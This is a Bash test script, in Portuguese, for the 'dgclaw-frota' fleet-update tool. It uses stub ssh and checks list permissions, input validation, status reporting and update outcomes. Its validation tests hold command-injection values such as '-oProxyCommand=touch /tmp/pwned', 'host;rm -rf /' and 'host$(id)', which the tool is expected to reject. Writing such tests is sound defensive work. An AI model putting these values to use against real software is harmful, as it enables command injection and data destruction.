@@ -1,0 +1,484 @@
+#!/usr/bin/env bash
+# scripts/frota/dgclaw-frota com ssh de mentira (tests/frota/stubs). Nada abre conexao e nada encosta em servidor:
+# a lista e o estado do stub vivem numa pasta temporaria.
+# Os bash -c e os ecos recebem texto de proposito entre aspas simples.
+# shellcheck disable=SC2016
+set -uo pipefail
+AQUI="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
+REPO="$(cd "$AQUI/../.." && pwd)"
+FROTA="$REPO/scripts/frota/dgclaw-frota"
+command -v jq >/dev/null || { echo "falta o jq no PATH" >&2; exit 1; }
+
+TMP="$(mktemp -d)" || { echo "frota: o mktemp -d falhou" >&2; exit 1; }
+case "$TMP" in /*) ;; *) echo "frota: mktemp devolveu '$TMP'" >&2; exit 1 ;; esac
+trap 'rm -rf "$TMP"' EXIT
+export STUB_ESTADO="$TMP/estado" STUB_LOG="$TMP/stub.log"
+export HOME="$TMP/home" DGCLAW_FROTA_LISTA="$TMP/clientes.json"
+mkdir -p "$STUB_ESTADO" "$HOME"
+PATH="$AQUI/stubs:$PATH"; export PATH
+
+FALHAS=0; TESTES=0
+ok() { TESTES=$((TESTES + 1)); printf '  ok     %s\n' "$1"; }
+mal() { TESTES=$((TESTES + 1)); FALHAS=$((FALHAS + 1)); printf '  FALHOU %s\n' "$1"; }
+igual() { if [ "$2" = "$3" ]; then ok "$1"; else mal "$1 (esperado '$2', veio '$3')"; fi; }
+afirma() { local d="$1"; shift; if "$@" >/dev/null 2>&1; then ok "$d"; else mal "$d"; fi; }
+nega() { local d="$1"; shift; if "$@" >/dev/null 2>&1; then mal "$d"; else ok "$d"; fi; }
+
+ZERO="$(printf 'a%.0s' $(seq 1 40))"
+# lista <json>: grava a lista com permissao 600.
+lista() { printf '%s\n' "$1" >"$DGCLAW_FROTA_LISTA"; chmod 600 "$DGCLAW_FROTA_LISTA"; }
+cliente() { # cliente <slug> <ssh> [ativo]
+    jq -cn --arg s "$1" --arg h "$2" --argjson a "${3:-true}" '{slug: $s, ssh: $h, porta: 22, ativo: $a}'
+}
+lista_de() { lista "{\"clientes\": [$(IFS=,; echo "$*")]}"; }
+reset() {
+    find "$STUB_ESTADO" -mindepth 1 -delete
+    : >"$STUB_LOG"; rm -f "$STUB_LOG".*
+    lista_de "$(cliente alfa host-alfa)" "$(cliente beta host-beta)"
+}
+# estado_out <disponivel> <afrente> <pers> <idade em horas> <erro: nulo|texto> [motivo]: o que o cliente devolve no roteiro estado.
+estado_out() {
+    local agora epoca erro='null' motivo='null'
+    agora="$(date -u +%s)"; epoca=$((agora - $4 * 3600))
+    [ "$5" = nulo ] || erro='{"motivo":"o GitHub nao respondeu"}'
+    [ -z "${6:-}" ] || motivo="\"$6\""
+    printf 'versao=1.2.3\ncommit=%s\nagora=%s\nestado={"disponivel":%s,"commits_a_frente":%s,"personalizacoes_locais":%s,"motivo":%s,"erro":%s,"verificado_em":"%s","instalado":{"commit":"%s"}}\n' \
+        "$ZERO" "$agora" "$1" "$2" "$3" "$motivo" "$erro" "$(date -u -d "@$epoca" +%Y-%m-%dT%H:%M:%S.000Z)" "${COMMIT_COMPARADO:-$ZERO}"
+}
+frota() { "$FROTA" "$@" >"$TMP/o.txt" 2>"$TMP/e.txt"; }
+frota_n() { "$FROTA" "$@" >"$TMP/o.txt" 2>"$TMP/e.txt" <&-; }   # sem entrada: nao ha terminal para a confirmacao
+chamadas_ssh() { grep -c '^ssh' "$STUB_LOG" 2>/dev/null || true; }
+
+echo "lista: permissao, dono e formato"
+reset
+chmod 644 "$DGCLAW_FROTA_LISTA"
+frota listar
+igual "permissao 644: recusa com 2" "2" "$?"
+afirma "permissao 644: diz como corrigir" grep -q "chmod 600" "$TMP/e.txt"
+afirma "permissao 644: diz a permissao que achou" grep -q "tem permissao 644" "$TMP/e.txt"
+chmod 660 "$DGCLAW_FROTA_LISTA"
+frota estado alfa
+igual "permissao 660: recusa com 2" "2" "$?"
+igual "recusada: nenhum ssh" "0" "$(chamadas_ssh)"
+chmod 640 "$DGCLAW_FROTA_LISTA"; frota listar
+igual "permissao 640: recusa" "2" "$?"
+chmod 700 "$DGCLAW_FROTA_LISTA"; frota listar
+igual "permissao 700 (executavel): recusa" "2" "$?"
+chmod 400 "$DGCLAW_FROTA_LISTA"; frota listar
+igual "permissao 400: aceita" "0" "$?"
+chmod 600 "$DGCLAW_FROTA_LISTA"
+if [ "$(id -u)" -eq 0 ]; then
+    chown 65534 "$DGCLAW_FROTA_LISTA"
+    frota listar
+    igual "lista de outro usuario: recusa com 2" "2" "$?"
+    afirma "lista de outro usuario: diz o motivo" grep -q "nao e do seu usuario" "$TMP/e.txt"
+    chown 0 "$DGCLAW_FROTA_LISTA"
+else
+    echo "  (pulado: o teste de dono precisa de root para trocar o dono do arquivo)"
+fi
+rm -f "$DGCLAW_FROTA_LISTA"; mkdir "$DGCLAW_FROTA_LISTA"; frota listar
+igual "lista que e uma pasta: recusa com 2" "2" "$?"
+afirma "lista que e uma pasta: diz que nao e arquivo comum" grep -q "nao e um arquivo comum" "$TMP/e.txt"
+rmdir "$DGCLAW_FROTA_LISTA"; frota listar
+igual "lista ausente: 2" "2" "$?"
+afirma "lista ausente: aponta o exemplo" grep -q "clientes.exemplo.json" "$TMP/e.txt"
+echo 'isto nao e json' >"$DGCLAW_FROTA_LISTA"; chmod 600 "$DGCLAW_FROTA_LISTA"; frota listar
+igual "JSON ruim: 2" "2" "$?"
+lista '{"clientes": "nao e lista"}'; frota listar
+igual "clientes que nao e lista: 2" "2" "$?"
+lista "{\"clientes\": [$(cliente alfa h1), $(cliente alfa h2)]}"; frota listar
+igual "slug repetido: 2" "2" "$?"
+afirma "slug repetido: diz o motivo" grep -q "aparece duas vezes" "$TMP/e.txt"
+lista '{"clientes": [{"slug": "alfa", "ssh": "h", "porta": 70000}]}'; frota listar
+igual "porta fora da faixa: 2" "2" "$?"
+lista '{"clientes": [{"slug": "alfa", "ssh": "h", "porta": "22; rm"}]}'; frota listar
+igual "porta nao numerica: 2" "2" "$?"
+for removido in '"sudo": "sudo"' '"sudo": "root"' '"url_painel": "https://painel.exemplo.com.br"' '"diagnostico_token_arquivo": "/tmp/token"'; do
+    lista "{\"clientes\": [{\"slug\": \"alfa\", \"ssh\": \"h\", $removido}]}"; frota listar
+    igual "campo removido ($removido): recusa com 2" "2" "$?"
+    afirma "campo removido: diz que a frota nao usa mais e que o ssh entra como root" grep -q "que a frota nao usa mais.*como o usuario da conexao, que precisa ser o root" "$TMP/e.txt"
+done
+
+echo "lista: o arquivo e aberto uma vez (a conferencia e a leitura usam o mesmo descritor)"
+nega "o programa nao reabre a lista por caminho depois de conferir" grep -nE 'jq[^<]*"\$arq"' "$FROTA"
+afirma "dono, modo e tipo saem do descritor aberto" grep -q 'stat -Lc .%F|%u|%a. "/proc/self/fd/\$fd"' "$FROTA"
+
+echo "lista: slug invalido"
+for ruim in "Alfa" "a" "-alfa" "alfa beta" "alfa;rm" "alfa/../x" "$(printf 'a%.0s' $(seq 1 41))" ""; do
+    lista "{\"clientes\": [$(jq -cn --arg s "$ruim" '{slug: $s, ssh: "h"}')]}"
+    frota listar
+    igual "slug '${ruim:0:12}' recusado" "2" "$?"
+done
+reset
+frota estado 'x;rm'
+igual "slug invalido na linha de comando: 2" "2" "$?"
+frota estado naoexiste
+igual "slug que nao esta na lista: 2" "2" "$?"
+igual "nenhum dos dois chegou ao ssh" "0" "$(chamadas_ssh)"
+
+echo "lista: destino ssh malicioso e recusado, e nenhum ssh roda"
+for ruim in '-oProxyCommand=touch /tmp/pwned' '-v' 'a b' 'host;rm -rf /' 'host$(id)' 'host`id`' 'user@host name' 'x|y' 'a&b' "a'b" 'a"b' 'user@-oFoo' 'u@h@h' '@host' 'a>b' 'a\b' 'host
+touch'; do
+    reset
+    lista "{\"clientes\": [$(jq -cn --arg h "$ruim" '{slug: "alfa", ssh: $h}')]}"
+    frota estado alfa; rc=$?
+    igual "destino '$(printf '%s' "$ruim" | tr '\n' ' ' | head -c 24)' recusado" "2" "$rc"
+    igual "destino recusado: nenhum ssh" "0" "$(chamadas_ssh)"
+done
+nega "o -oProxyCommand nao virou arquivo" test -e /tmp/pwned
+
+echo "listar"
+reset
+lista "{\"clientes\": [$(cliente alfa host-alfa), $(cliente beta host-beta false)]}"
+frota listar
+igual "listar sai com 0" "0" "$?"
+afirma "listar mostra os dois" bash -c 'grep -q "^alfa " "$1" && grep -q "^beta " "$1"' _ "$TMP/o.txt"
+igual "listar nao toca em servidor" "0" "$(chamadas_ssh)"
+
+echo "estado: so le o que o cliente ja tem registrado"
+reset
+frota estado alfa
+igual "estado sai com 0" "0" "$?"
+afirma "mostra versao e commit curto" grep -q "versao: 1.2.3 (aaaaaaa)" "$TMP/o.txt"
+afirma "mostra a versao nova a frente" grep -q "ha versao nova, 3 mudanca(s) a frente da main" "$TMP/o.txt"
+afirma "mostra que nao ha personalizacao" grep -q "personalizacoes: nenhuma registrada" "$TMP/o.txt"
+afirma "mostra a verificacao" grep -q "verificacao: ok" "$TMP/o.txt"
+afirma "o cruzamento nao verificado e dito, com o caminho para conferir" grep -q "cruzamento nao verificado (para conferir: dgclaw-frota atualizar alfa --ensaio)" "$TMP/o.txt"
+nega "nunca diz que nao cruzam sem ter simulado" grep -q "cruzam com a versao nova: nao$" "$TMP/o.txt"
+nega "so um cliente foi lido" grep -q "host-beta" "$STUB_LOG"
+afirma "ssh com BatchMode" grep -q "\[BatchMode=yes\]" "$STUB_LOG"
+afirma "ssh com StrictHostKeyChecking=yes" grep -q "\[StrictHostKeyChecking=yes\]" "$STUB_LOG"
+afirma "ssh com ConnectTimeout=15" grep -q "\[ConnectTimeout=15\]" "$STUB_LOG"
+afirma "o destino vem logo depois do --, sem sudo" grep -q "\[--\] \[host-alfa\] \[bash -s\]" "$STUB_LOG"
+nega "nunca usa sudo no comando remoto" grep -q "sudo" "$STUB_LOG" "$STUB_LOG.roteiros"
+afirma "a verificacao do estado e so leitura (--so-ler)" grep -q "host-alfa vsl" "$STUB_LOG.roteiros"
+nega "o estado nunca roda a verificacao que checa a versao (vsp)" grep -q " vsp " "$STUB_LOG.roteiros"
+nega "o estado nunca pede a prova (vcp)" grep -q " vcp " "$STUB_LOG.roteiros"
+afirma "o estado mostra a data da ultima checagem" grep -q "ultima checagem de versao: 20" "$TMP/o.txt"
+nega "o estado nunca roda o atualizar de verdade" grep -q " atualizar " "$STUB_LOG.roteiros"
+nega "o estado nunca roda a simulacao (que usa git no cliente)" grep -q " simular" "$STUB_LOG.roteiros"
+nega "o roteiro do estado nao chama git no cliente" bash -c 'sed -n "/^        estado) cat <</,/^FIM/p" "$1" | grep -q "git"' _ "$FROTA"
+reset
+estado_out true 5 2 1 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+igual "personalizacoes: o estado sai com 0" "0" "$?"
+afirma "personalizacoes locais" grep -q "personalizacoes: sim (2 commit(s) locais)" "$TMP/o.txt"
+nega "com personalizacoes tambem nao simula" grep -q " simular" "$STUB_LOG.roteiros"
+reset
+estado_out false 0 0 1 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+afirma "em dia (checagem recente, sem erro, do commit instalado): nao se aplica" grep -q "cruzam com a versao nova: nao se aplica (nada novo)" "$TMP/o.txt"
+afirma "em dia: diz em dia com a main" grep -q "atualizacao: em dia com a main" "$TMP/o.txt"
+reset
+estado_out false 0 0 240 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+nega "checagem de 10 dias atras: NAO diz em dia" grep -q "em dia com a main" "$TMP/o.txt"
+afirma "checagem de 10 dias atras: diz que nao tem estado atual e mostra a data" grep -q "sem estado atual (ultima checagem em 20.*velha, com erro ou de outro commit)" "$TMP/o.txt"
+reset
+estado_out false 0 0 1 erro >"$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+nega "checagem com erro: NAO diz em dia" grep -q "em dia com a main" "$TMP/o.txt"
+reset
+estado_out false 0 0 1 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+sed -i 's/"verificado_em":"[^"]*"/"verificado_em":"isto nao e data"/' "$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+nega "data ilegivel: NAO diz em dia" grep -q "em dia com a main" "$TMP/o.txt"
+reset
+COMMIT_COMPARADO="$(printf 'b%.0s' $(seq 1 40))" estado_out false 0 0 1 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+nega "checagem de outro commit (apos reversao): NAO diz em dia" grep -q "em dia com a main" "$TMP/o.txt"
+afirma "checagem de outro commit: diz que nao serve" grep -q "velha, com erro ou de outro commit" "$TMP/o.txt"
+reset
+printf 'versao=1.2.3\ncommit=%s\nagora=%s\nestado={}\n' "$ZERO" "$(date -u +%s)" >"$STUB_ESTADO/host-alfa.estado.out"
+frota estado alfa
+nega "estado {}: NAO diz em dia" grep -q "em dia com a main" "$TMP/o.txt"
+afirma "estado {}: inconclusivo" grep -q "checagem gravada pelo cliente esta incompleta (inconclusivo)" "$TMP/o.txt"
+reset
+printf '{"ok":false,"versao":"1.2.3","commit":"%s","itens":[{"id":"seguranca","estado":"falha","motivo":"janela de risco","o_que_fazer":"aplicar"},{"id":"prova","agente":"ana","estado":"falha","motivo":"sem resposta","o_que_fazer":"ver"}]}\n' "$ZERO" >"$STUB_ESTADO/host-alfa.vsl.out"
+echo 1 >"$STUB_ESTADO/host-alfa.vsl.rc"
+frota estado alfa
+igual "verificacao com FALHA no cliente: estado sai com 1" "1" "$?"
+afirma "lista os itens com falha" grep -q "verificacao: falhou: FALHA em prova:ana,seguranca" "$TMP/o.txt"
+nega "o motivo e o que fazer vindos do cliente nao vao para a tela" grep -q "janela de risco\|sem resposta\|aplicar" "$TMP/o.txt"
+afirma "orientacao fixa da propria frota" grep -q 'rode `dgclaw implantacao verificar` no servidor do cliente para ver o detalhe' "$TMP/o.txt"
+reset
+printf 'esta ferramenta nao existe\n' >"$STUB_ESTADO/host-alfa.vsl.out"; echo 127 >"$STUB_ESTADO/host-alfa.vsl.rc"
+frota estado alfa
+igual "verificacao indisponivel (127): o estado sai com 1" "1" "$?"
+afirma "cliente antigo sem o comando: indisponivel" grep -q "verificacao: indisponivel" "$TMP/o.txt"
+
+echo "verificar"
+reset
+frota verificar alfa
+igual "verificar sai com 0" "0" "$?"
+afirma "verificar pede a prova por padrao" grep -q "host-alfa vcp" "$STUB_LOG.roteiros"
+reset
+frota verificar --todos --sem-prova
+nega "--sem-prova nao pede a prova" grep -q " vcp " "$STUB_LOG.roteiros"
+igual "--sem-prova verifica os dois clientes" "2" "$(grep -c ' vsp ' "$STUB_LOG.roteiros")"
+reset
+echo 255 >"$STUB_ESTADO/host-alfa.rc"
+frota verificar --todos
+igual "um cliente fora do ar: sai com 1" "1" "$?"
+afirma "o seguinte foi verificado" grep -q "host-beta vcp" "$STUB_LOG.roteiros"
+afirma "explica o ssh" grep -q "o ssh nao conectou" "$TMP/o.txt"
+
+echo "verificar: os estados dos itens chegam ate a equipe"
+reset
+printf '{"ok":true,"itens":[{"id":"versao","estado":"ok","motivo":"x","o_que_fazer":""}]}\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota verificar alfa
+afirma "tudo ok: verificacao: ok" grep -q "verificacao: ok$" "$TMP/o.txt"
+printf '{"ok":true,"itens":[{"id":"atualizacao","estado":"aviso","motivo":"x","o_que_fazer":"y"}]}\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota verificar alfa
+igual "aviso nao derruba o codigo" "0" "$?"
+afirma "aviso: com avisos" grep -q "verificacao: com avisos: 1 aviso(s)" "$TMP/o.txt"
+printf '{"ok":true,"itens":[{"id":"seguranca","estado":"inconclusivo","motivo":"x","o_que_fazer":"y"},{"id":"atualizacao","estado":"aviso","motivo":"x","o_que_fazer":"y"}]}\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota verificar alfa
+igual "inconclusivo nao derruba o codigo" "0" "$?"
+afirma "inconclusivo: inconclusiva, e nao ok" grep -q "verificacao: inconclusiva: 1 item(ns) inconclusivo(s) e 1 aviso(s)" "$TMP/o.txt"
+nega "inconclusivo nunca aparece como ok" grep -q "verificacao: ok" "$TMP/o.txt"
+printf '{"ok":false,"itens":[{"id":"seguranca","estado":"falha","motivo":"x","o_que_fazer":"y"}]}\n' >"$STUB_ESTADO/host-alfa.vcp.out"; echo 1 >"$STUB_ESTADO/host-alfa.vcp.rc"
+frota verificar alfa
+igual "falha: sai com 1" "1" "$?"
+afirma "falha: falhou" grep -q "verificacao: falhou: FALHA em seguranca" "$TMP/o.txt"
+rm -f "$STUB_ESTADO/host-alfa.vcp.rc"
+printf 'isto nao e json\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota verificar alfa
+igual "resposta que nao e JSON: sai com 1" "1" "$?"
+afirma "resposta que nao e JSON: indisponivel" grep -q "verificacao: indisponivel" "$TMP/o.txt"
+
+echo "verificar: resposta incompleta ou incoerente nunca vira ok"
+reset
+OKJ='{"ok":true,"itens":[{"id":"versao","estado":"ok","motivo":"x","o_que_fazer":""}]}'
+incompleta() { # incompleta <descricao> <json> <rc do ssh>
+    printf '%s\n' "$2" >"$STUB_ESTADO/host-alfa.vcp.out"; echo "$3" >"$STUB_ESTADO/host-alfa.vcp.rc"
+    frota verificar alfa
+    igual "$1: sai com 1" "1" "$?"
+    afirma "$1: indisponivel" grep -q "verificacao: indisponivel" "$TMP/o.txt"
+    nega "$1: nao diz ok" grep -q "verificacao: ok" "$TMP/o.txt"
+}
+incompleta "ssh caiu depois do JSON positivo (codigo 255)" "$OKJ" 255
+incompleta "prazo estourado depois do JSON positivo (124)" "$OKJ" 124
+incompleta "codigo de saida 2 com JSON positivo" "$OKJ" 2
+incompleta "codigo 127 com JSON positivo" "$OKJ" 127
+incompleta "lista de itens vazia" '{"ok":true,"itens":[]}' 0
+incompleta "estado de item desconhecido" '{"ok":true,"itens":[{"id":"x","estado":"talvez","motivo":"m","o_que_fazer":""}]}' 0
+incompleta "item sem id" '{"ok":true,"itens":[{"estado":"ok","motivo":"m","o_que_fazer":""}]}' 0
+incompleta "ok verdadeiro com item em falha" '{"ok":true,"itens":[{"id":"x","estado":"falha","motivo":"m","o_que_fazer":"y"}]}' 0
+incompleta "ok falso sem nenhuma falha" '{"ok":false,"itens":[{"id":"x","estado":"ok","motivo":"m","o_que_fazer":""}]}' 1
+incompleta "ok verdadeiro mas a CLI saiu com 1" "$OKJ" 1
+incompleta "ok falso mas a CLI saiu com 0" '{"ok":false,"itens":[{"id":"x","estado":"falha","motivo":"m","o_que_fazer":"y"}]}' 0
+incompleta "ok que nao e booleano" '{"ok":"true","itens":[{"id":"x","estado":"ok","motivo":"m","o_que_fazer":""}]}' 0
+rm -f "$STUB_ESTADO/host-alfa.vcp.rc"
+
+echo "atualizar: sem --sim nao executa nada"
+reset
+frota_n atualizar alfa
+igual "sem --sim e sem terminal: sai com 2" "2" "$?"
+afirma "mostra o plano" grep -q "Plano: rodar \"dgclaw atualizar\" em 1 cliente(s)" "$TMP/o.txt"
+afirma "diz que nada foi feito" grep -q "Nada foi feito em nenhum cliente" "$TMP/e.txt"
+igual "nenhum ssh foi aberto" "0" "$(chamadas_ssh)"
+frota atualizar alfa --ensaio --sim
+igual "--ensaio com --sim se contradizem: 2" "2" "$?"
+frota estado alfa --sim
+igual "--sim so em atualizar: 2" "2" "$?"
+
+echo "atualizar --ensaio: so le"
+reset
+frota atualizar --todos --ensaio
+igual "ensaio sai com 0" "0" "$?"
+afirma "o ensaio nao pede confirmacao e roda a simulacao" grep -q "host-alfa simular" "$STUB_LOG.roteiros"
+nega "o ensaio nunca roda o atualizar de verdade" grep -q " atualizar " "$STUB_LOG.roteiros"
+afirma "tem a tabela de resumo" grep -q "^CLIENTE .*ANTES .*DEPOIS .*VERIFICACAO .*MOTIVO" "$TMP/o.txt"
+afirma "simulacao livre: diz isso" grep -q "ensaio: simulacao livre, nenhuma personalizacao cruza" "$TMP/o.txt"
+reset
+printf 'Nao deu certo: conflito.\nNada foi mudado.\n' >"$STUB_ESTADO/host-alfa.simular.out"; echo 21 >"$STUB_ESTADO/host-alfa.simular.rc"
+frota atualizar alfa --ensaio
+igual "ensaio com conflito confirmado: sai com 0" "0" "$?"
+afirma "conflito confirmado: diz isso" grep -q "ensaio: conflito de personalizacao confirmado" "$TMP/o.txt"
+nega "conflito confirmado: nao diz sem bloqueio" grep -q "sem bloqueio" "$TMP/o.txt"
+reset
+echo 255 >"$STUB_ESTADO/host-alfa.simular.rc"
+printf 'ssh: connect to host: Connection refused\n' >"$STUB_ESTADO/host-alfa.simular.out"
+frota atualizar alfa --ensaio
+igual "simulacao nao concluida: o lote sai com 1" "1" "$?"
+afirma "simulacao nao concluida: FALHA" grep -q "FALHA: a simulacao nao foi concluida" "$TMP/o.txt"
+afirma "simulacao nao concluida: na tabela" grep -q "ensaio: simulacao nao concluida" "$TMP/o.txt"
+
+reset
+printf 'Aviso: nao consegui criar a worktree de ensaio.\nNao deu certo: nao consegui ensaiar a reaplicacao das personalizacoes.\n' >"$STUB_ESTADO/host-alfa.simular.out"; echo 22 >"$STUB_ESTADO/host-alfa.simular.rc"
+frota atualizar alfa --ensaio
+igual "ensaio que nao pode ensaiar (22): o lote sai com 1" "1" "$?"
+afirma "ensaio 22: diz cruzamento nao verificado" grep -q "cruzamento nao verificado" "$TMP/o.txt"
+nega "ensaio 22: nunca diz simulacao livre" grep -q "simulacao livre" "$TMP/o.txt"
+reset
+printf 'SIMULACAO: nada sera mudado.\n' >"$STUB_ESTADO/host-alfa.simular.out"
+frota atualizar alfa --ensaio
+igual "simulacao que saiu 0 mas nao chegou ao fim: o lote sai com 1" "1" "$?"
+nega "simulacao sem o fim: nunca diz livre" grep -q "simulacao livre" "$TMP/o.txt"
+
+echo "atualizar --sim: parado, atualizado, em dia"
+reset
+printf 'Nao deu certo: a atualizacao muda o que esta instalado e eu ainda nao tenho o ok do dono.\nO que fazer: mostre ao dono.\n Nada foi mudado (parei antes do backup).\n' >"$STUB_ESTADO/host-alfa.atualizar.out"
+echo 20 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+igual "parado (codigo 20, falta parecer/ok do dono): sai com 0" "0" "$?"
+afirma "registra parado com o motivo" grep -q "parado: falta o parecer ou o ok do dono" "$TMP/o.txt"
+afirma "a tabela mostra o motivo" grep -q "^alfa .*parado: " "$TMP/o.txt"
+igual "um atualizar so, sem repetir nem forcar" "1" "$(grep -c ' atualizar | ' "$STUB_LOG.roteiros")"
+reset
+printf 'Nao deu certo: conflito.\nNada foi mudado.\n' >"$STUB_ESTADO/host-alfa.atualizar.out"; echo 21 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+igual "parado (codigo 21, conflito de personalizacao): sai com 0" "0" "$?"
+afirma "registra o conflito" grep -q "parado: uma personalizacao cruza com a versao nova" "$TMP/o.txt"
+reset
+printf 'Nao deu certo: o git fetch falhou.\nO que fazer: confira a internet.\nNada foi mudado ainda: o backup nem chegou a ser feito.\n' >"$STUB_ESTADO/host-alfa.atualizar.out"; echo 1 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+igual "erro operacional antes do backup (codigo 1, mesmo com a frase Nada foi mudado): FALHA, sai com 1" "1" "$?"
+afirma "erro operacional: nao e registrado como parado" grep -q "FALHA: o dgclaw atualizar nao terminou (codigo 1)" "$TMP/o.txt"
+nega "erro operacional: nao diz parado" grep -q "^   parado:" "$TMP/o.txt"
+reset
+printf 'Nao deu certo: o ok do dono.\n' >"$STUB_ESTADO/host-alfa.atualizar.out"; echo 20 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+nega "nunca passa --ok-do-dono nem --forcar" grep -q -- "--ok-do-dono\|--forcar\|--sem-personalizacoes\|--apesar" "$STUB_LOG" "$STUB_LOG.roteiros"
+reset
+printf 'Nao deu certo: falta o parecer.\n' >"$STUB_ESTADO/host-alfa.atualizar.out"; echo 20 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+PEND_JSON='{"ok":false,"versao":"1.2.3","commit":"x","itens":[{"id":"atualizacao","estado":"falha","motivo":"ha versao nova (1.2.3 para 1.3.0) e a faixa vai aparecer","o_que_fazer":"atualize"},{"id":"versao","estado":"ok","motivo":"DG Claw 1.2.3","o_que_fazer":""}]}'
+printf '%s\n' "$PEND_JSON" >"$STUB_ESTADO/host-alfa.vcp.out"; echo 1 >"$STUB_ESTADO/host-alfa.vcp.rc"
+frota atualizar alfa --sim
+igual "parado (20) com so a versao nova pendente: o lote sai com 0" "0" "$?"
+afirma "a versao pendente nao conta e isso e dito" grep -q "verificacao: ok (a versao nova pendente, que causou a parada, nao conta)" "$TMP/o.txt"
+echo 21 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+igual "parado (21) com so a versao nova pendente: o lote sai com 0" "0" "$?"
+jq -c '.itens += [{id: "servico-web", estado: "falha", motivo: "parado", o_que_fazer: "ver"}]' <<<"$PEND_JSON" >"$STUB_ESTADO/host-alfa.vcp.out"
+frota atualizar alfa --sim
+igual "parado (21) com falha independente: o lote sai com 1" "1" "$?"
+afirma "a falha independente aparece" grep -q "FALHA em servico-web" "$TMP/o.txt"
+nega "a pendencia de versao nao aparece como falha" grep -q "FALHA em .*atualizacao" "$TMP/o.txt"
+echo 1 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+printf '%s\n' "$PEND_JSON" >"$STUB_ESTADO/host-alfa.vcp.out"
+frota atualizar alfa --sim
+igual "falha de verdade (codigo 1) com versao pendente: continua falha, sai com 1" "1" "$?"
+afirma "sem parada, a versao pendente conta" grep -q "FALHA em atualizacao" "$TMP/o.txt"
+echo 0 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+igual "atualizou (0) e a verificacao ainda acusa a versao: falha, sai com 1" "1" "$?"
+reset
+estado_out false 0 0 1 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+printf '%s\n' "$PEND_JSON" >"$STUB_ESTADO/host-alfa.vcp.out"; echo 1 >"$STUB_ESTADO/host-alfa.vcp.rc"
+frota atualizar alfa --sim
+igual "em dia (sem parada) e a verificacao acusa a versao: sai com 1" "1" "$?"
+reset
+frota atualizar alfa --sim
+igual "atualizado: sai com 0" "0" "$?"
+afirma "diz atualizado" grep -q "atualizado: o dgclaw atualizar terminou sem erro" "$TMP/o.txt"
+afirma "roda a verificacao depois, com prova" grep -q "host-alfa vcp" "$STUB_LOG.roteiros"
+reset
+estado_out false 0 0 1 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+frota atualizar alfa --sim --sem-prova
+nega "em dia (checagem recente e sem erro): nao roda o atualizar" grep -q " atualizar | " "$STUB_LOG.roteiros"
+afirma "em dia: o motivo da tabela" grep -q "^alfa .* em dia" "$TMP/o.txt"
+afirma "--sem-prova vai para a verificacao" grep -q "host-alfa vsp" "$STUB_LOG.roteiros"
+reset
+estado_out false 0 0 240 nulo >"$STUB_ESTADO/host-alfa.estado.out"
+frota atualizar alfa --sim --sem-prova
+afirma "checagem de 10 dias atras: NAO pula, roda o atualizar" grep -q " atualizar | " "$STUB_LOG.roteiros"
+afirma "checagem velha: diz que nao tem estado atual" grep -q "sem estado atual (ultima checagem em 20" "$TMP/o.txt"
+nega "checagem velha: nao diz em dia" grep -q "em dia: nada a atualizar" "$TMP/o.txt"
+reset
+estado_out false 0 0 1 erro >"$STUB_ESTADO/host-alfa.estado.out"
+frota atualizar alfa --sim --sem-prova
+afirma "checagem com erro (GitHub nao respondeu): NAO pula" grep -q " atualizar | " "$STUB_LOG.roteiros"
+reset
+printf '{"ok":true,"itens":[{"id":"seguranca","estado":"inconclusivo","motivo":"x","o_que_fazer":"y"}]}\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota atualizar alfa --sim
+igual "verificacao inconclusiva depois de atualizar: sai com 0" "0" "$?"
+afirma "a tabela mostra inconclusiva, nao ok" grep -q "^alfa .*inconclusiva" "$TMP/o.txt"
+reset
+printf 'isto nao e json\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota atualizar alfa --sim
+igual "verificacao indisponivel depois de atualizar: sai com 1" "1" "$?"
+reset
+echo 255 >"$STUB_ESTADO/host-alfa.vcp.rc"
+printf 'x\n' >"$STUB_ESTADO/host-alfa.vcp.out"
+frota atualizar alfa --sim
+igual "ssh que caiu na verificacao posterior: sai com 1" "1" "$?"
+reset
+printf 'A atualizacao parou em: baixando a versao nova.\nSeus dados estao salvos no backup /var/backups/x.\n' >"$STUB_ESTADO/host-alfa.atualizar.out"
+echo 1 >"$STUB_ESTADO/host-alfa.atualizar.rc"
+frota atualizar alfa --sim
+igual "falhou de verdade (depois do backup): sai com 1" "1" "$?"
+afirma "diz que falhou, nao que parou" grep -q "FALHA: o dgclaw atualizar nao terminou (codigo 1)" "$TMP/o.txt"
+
+echo "atualizar --sim: um cliente falha e o seguinte continua"
+reset
+lista_de "$(cliente alfa host-alfa)" "$(cliente beta host-beta)" "$(cliente gama host-gama)"
+echo 255 >"$STUB_ESTADO/host-alfa.rc"
+frota atualizar --todos --sim
+igual "saida 1 no fim" "1" "$?"
+afirma "o segundo cliente foi atualizado" grep -q "host-beta atualizar" "$STUB_LOG.roteiros"
+afirma "o terceiro tambem" grep -q "host-gama atualizar" "$STUB_LOG.roteiros"
+afirma "a tabela traz os tres" bash -c 'grep -q "^alfa .*falhou" "$1" && grep -q "^beta " "$1" && grep -q "^gama " "$1"' _ "$TMP/o.txt"
+afirma "diz que algum falhou" grep -q "Algum cliente falhou" "$TMP/o.txt"
+
